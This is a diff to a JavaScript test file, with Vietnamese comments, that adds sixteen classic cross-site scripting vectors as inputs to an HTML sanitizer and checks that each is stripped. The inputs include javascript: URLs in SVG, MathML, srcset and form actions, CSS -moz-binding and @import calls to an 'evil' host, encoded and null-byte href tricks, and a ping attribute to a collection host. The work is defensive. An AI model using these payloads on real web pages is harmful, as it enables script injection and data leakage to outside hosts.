@@ -111,6 +111,40 @@ ck('"<<" trước thẻ bị bỏ không dựng thành <script>', sanitizeChapte
 ck('chữ có <3 và >5 không bị nuốt', sanitizeChapterHtml('Chữ <3 và >5').indexOf('3') >= 0 && sanitizeChapterHtml('Chữ <3 và >5').indexOf('5') >= 0, sanitizeChapterHtml('Chữ <3 và >5'), 'còn chữ');
 ck('chuỗi rất lớn bị chặn', sanitizeChapterHtml('a'.repeat(5 * 1024 * 1024)) === '', 'chặn', '');
 
+/* ---- 4b. Vector nguy hiểm kinh điển — phải BIẾN MẤT khỏi đầu ra (không chỉ
+   “không khớp regex”): xlink:href, -moz-binding, @import, url(data:), entity
+   mã hoá… Đây là những mẫu đã từng được báo trong rà soát bảo mật; nếu ai đó
+   chỉnh SAFE_ATTRS/safeStyleValue làm hở chúng thì bài này đỏ ngay. ---- */
+const vectorCases = [
+  ['svg > a xlink:href javascript', '<svg><a xlink:href="javascript:alert(1)">bấm</a></svg>', ['xlink:href', 'javascript:']],
+  ['svg > image xlink:href data html', '<svg><image xlink:href="data:image/svg+xml;base64,PHN2Zz4="></image></svg>', ['xlink:href', 'data:image/svg']],
+  ['svg > use xlink:href', '<svg><use xlink:href="//evil/sprite.svg#x"></use></svg>', ['xlink:href']],
+  ['math href javascript', '<math><mtext><a href="javascript:alert(1)">x</a></mtext></math>', ['javascript:']],
+  ['style -moz-binding', '<div style="-moz-binding:url(//evil/x.xml#xss)">a</div>', ['-moz-binding', 'evil']],
+  ['style behavior url', '<div style="behavior:url(#default#VML)">a</div>', ['behavior']],
+  ['style @import', '<div style="background:red;@import url(//evil/x.css)">a</div>', ['@import', 'evil']],
+  ['style url(data:)', '<div style="background:url(data:text/html;base64,PHNjcmlwdD4=)">a</div>', ['data:text/html']],
+  ['style url(javascript:)', '<div style="background:url(javascript:alert(1))">a</div>', ['javascript:']],
+  ['href encode entity javascript', '<a href="javascript&#58;alert(1)">bấm</a>', ['javascript']],
+  ['href encode backslash', '<a href="java\\script:alert(1)">bấm</a>', ['javascript']],
+  ['href null byte', '<a href="java\u0000script:alert(1)">bấm</a>', ['javascript:']],
+  ['srcset javascript lẫn lộn', '<img srcset="x 1x, javascript:alert(1) 2x">', ['javascript:']],
+  ['form action javascript', '<form action="javascript:alert(1)"><button>Gửi</button></form>', ['javascript:', '<form']],
+  ['input formaction', '<input type="image" formaction="javascript:alert(1)">', ['javascript:', '<input']],
+  ['a ping tới host ngoài', '<a href="https://a.test/" ping="https://evil/collect">x</a>', ['ping=']],
+];
+for (const [name, input, mustNotHave] of vectorCases) {
+  const out = sanitizeChapterHtml(input);
+  const low = out.toLowerCase();
+  const leaked = mustNotHave.filter((bad) => low.includes(String(bad).toLowerCase()));
+  ck('vector biến mất: ' + name, leaked.length === 0, leaked.length ? out : 'sạch', 'không còn: ' + mustNotHave.join(', '));
+}
+/* srcset hợp lệ nhưng CÓ mục độc: giữ mục tốt, bỏ mục độc */
+ck('srcset lọc mục độc, giữ mục tốt',
+   sanitizeChapterHtml('<img srcset="https://a.test/x.jpg 1x, javascript:alert(1) 2x">') === '<img srcset="https://a.test/x.jpg 1x">',
+   sanitizeChapterHtml('<img srcset="https://a.test/x.jpg 1x, javascript:alert(1) 2x">'),
+   '<img srcset="https://a.test/x.jpg 1x">');
+
 /* ---- 5. kiểm bằng DOM THẬT: đầu ra không được dựng phần tử hay thuộc tính
    nguy hiểm nào (đây là lớp kiểm đúng thứ trình duyệt nhìn thấy) ---- */
 import { createRequire } from 'module';
